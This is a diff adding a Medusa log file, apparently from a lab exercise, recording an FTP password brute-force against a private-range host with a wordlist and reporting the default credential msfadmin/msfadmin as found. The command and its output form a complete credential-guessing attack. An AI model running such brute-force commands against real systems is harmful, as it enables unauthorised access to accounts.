@@ -1,0 +1,4 @@
+# Medusa v.2.3 (2026-12-01 16:28:53)
+# medusa -h 192.168.56.101 -u msfadmin -P wordlists/senhas.txt -M ftp -t 1 -f -O resultados/ftp-medusa.txt 
+2026-12-01 16:29:10 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+# Medusa has finished (2026-12-01 16:29:10).
